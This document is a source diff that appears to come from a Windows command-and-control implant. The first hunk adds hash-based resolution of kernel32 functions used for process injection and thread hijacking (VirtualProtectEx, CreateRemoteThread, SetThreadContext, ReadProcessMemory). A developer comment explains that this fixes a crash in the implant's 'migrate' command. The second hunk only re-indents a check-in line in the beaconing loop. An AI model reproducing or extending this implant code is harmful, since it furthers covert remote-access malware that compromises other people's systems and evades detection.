@@ -324,6 +324,25 @@ VOID resolve_apis(PINSTANCE inst) {
     inst->Win32.OpenProcess          = (fnOpenProcess)resolve_function(k32, H_OPENPROCESS);
     inst->Win32.WriteProcessMemory   = (fnWriteProcessMemory)resolve_function(k32, H_WRITEPROCESSMEMORY);
     inst->Win32.VirtualAllocEx       = (fnVirtualAllocEx)resolve_function(k32, H_VIRTUALALLOCEX);
+    // P2 W3 gate caught a latent trap: table fields declared in common.h
+    // but never assigned here stay NULL and any command calling them dies
+    // with a NULL-call fault (migrate died at VirtualProtectEx, proven
+    // live via VEH). Assign the full kernel32-resolvable set; the WinHttp
+    // block stays for the P4 winhttp transport (module not loaded yet).
+    inst->Win32.VirtualProtectEx     = (fnVirtualProtectEx)resolve_function(k32, H_VIRTUALPROTECTEX);
+    inst->Win32.CreateRemoteThread   = (fnCreateRemoteThread)resolve_function(k32, H_CREATEREMOTETHREAD);
+    inst->Win32.GetThreadContext     = (fnGetThreadContext)resolve_function(k32, H_GETTHREADCONTEXT);
+    inst->Win32.SetThreadContext     = (fnSetThreadContext)resolve_function(k32, H_SETTHREADCONTEXT);
+    inst->Win32.OpenThread           = (fnOpenThread)resolve_function(k32, H_OPENTHREAD);
+    inst->Win32.CreateFileMappingA   = (fnCreateFileMappingA)resolve_function(k32, H_CREATEFILEMAPPINGA);
+    inst->Win32.MapViewOfFile        = (fnMapViewOfFile)resolve_function(k32, H_MAPVIEWOFFILE);
+    inst->Win32.UnmapViewOfFile      = (fnUnmapViewOfFile)resolve_function(k32, H_UNMAPVIEWOFFILE);
+    inst->Win32.VirtualQuery         = (fnVirtualQuery)resolve_function(k32, H_VIRTUALQUERY);
+    inst->Win32.DuplicateHandle      = (fnDuplicateHandle)resolve_function(k32, H_DUPLICATEHANDLE);
+    inst->Win32.ReadProcessMemory    = (fnReadProcessMemory)resolve_function(k32, H_READPROCESSMEMORY);
+    inst->Win32.VirtualFreeEx        = (fnVirtualFreeEx)resolve_function(k32, H_VIRTUALFREEEX);
+    inst->Win32.VirtualQueryEx       = (fnVirtualQueryEx)resolve_function(k32, H_VIRTUALQUERYEX);
+    inst->Win32.GetFileAttributesW   = (fnGetFileAttributesW)resolve_function(k32, H_GETFILEATTRIBUTESW);
     inst->Win32.QueueUserAPC         = (fnQueueUserAPC)resolve_function(k32, H_QUEUEUSERAPC);
     inst->Win32.ResumeThread         = (fnResumeThread)resolve_function(k32, H_RESUMETHREAD);
     inst->Win32.CreateProcessW       = (fnCreateProcessW)resolve_function(k32, H_CREATEPROCESSW);
@@ -1063,7 +1082,7 @@ VOID agent_main(PINSTANCE inst) {
                 inst->Win32.Sleep(checkin_retry_ms);
 
             DWORD checkin_len = 0;
-            BYTE* checkin_msg = build_checkin_msg(inst, &checkin_len);
+                    BYTE* checkin_msg = build_checkin_msg(inst, &checkin_len);
             if (!checkin_msg) continue;
 
             BYTE* resp = NULL;
